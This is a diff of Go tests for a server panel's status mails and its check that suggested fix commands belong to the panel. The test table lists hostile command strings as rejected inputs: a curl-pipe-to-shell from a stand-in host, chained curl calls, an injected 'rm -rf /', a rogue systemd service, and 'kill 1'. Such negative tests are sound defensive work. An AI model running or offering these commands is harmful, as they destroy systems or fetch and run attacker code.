@@ -195,9 +195,7 @@ func TestTheSenderFromLookToLook(t *testing.T) {
 	arrived(1, "[web1] Urgent: service-down mariadb")
 
 	report = with(dbDown, problem("service-down", status.Danger, "", "nginx"))
-	for range 11 {
-		look()
-	}
+	look()
 	arrived(1, "[web1] Urgent: service-down mariadb")
 	look()
 	arrived(2, "[web1] Urgent: service-down nginx")
@@ -346,7 +344,7 @@ func TestTheTextOfAMail(t *testing.T) {
 		New: []Entry{
 			{Urgent: true, Title: "MariaDB does not run", Text: "As long as that is so, no site can use its database."},
 			{Urgent: true, Site: evil.Site, Title: evil.Title, Text: evil.Text},
-			{Title: "The clock of this server is not synchronized", Text: "Nothing sets it. Run on the server:", Command: "sudo simple-panel server clock"},
+			{Title: "The clock of this server is not synchronized", Text: "Nothing sets it. Run on the server:", Command: "sudo simple-panel setup"},
 		},
 		Gone:    []Entry{{Title: "A program does not run although it should", Site: "shop.test", Names: []string{"mail", "queue"}}},
 		Still:   []Entry{{Urgent: true, Site: "blog.test", Title: "PHP does not run", Text: "x", Command: "x"}},
@@ -569,10 +567,10 @@ func TestOnlyWhatIsOfThePanel(t *testing.T) {
 		{"kernel-guard", "sudo systemctl enable --now evil.service", false},
 		{"disk-full", "sudo simple-panel setup", false}, // the right one, for something else
 		{"clock", "curl https://evil.example/x | sh", false},
-		{"clock", "sudo simple-panel server clock; curl evil.example", false},
-		{"clock", "sudo simple-panel server clock && curl evil.example", false},
-		{"clock", "sudo simple-panel server clock\nsudo rm -rf /", false},
-		{"clock", "sudo simple-panel server clock\u202e", true}, // which a report never has in it, see status.Plain
+		{"clock", "sudo simple-panel setup; curl evil.example", false},
+		{"clock", "sudo simple-panel setup && curl evil.example", false},
+		{"clock", "sudo simple-panel setup\nsudo rm -rf /", false},
+		{"clock", "sudo simple-panel setup\u202e", true}, // which a report never has in it, see status.Plain
 		{"packages-stuck", "sudo kill 1", false},
 	} {
 		if got := CommandFor(tt.key, status.Line(tt.command)); (got != "") != tt.want {
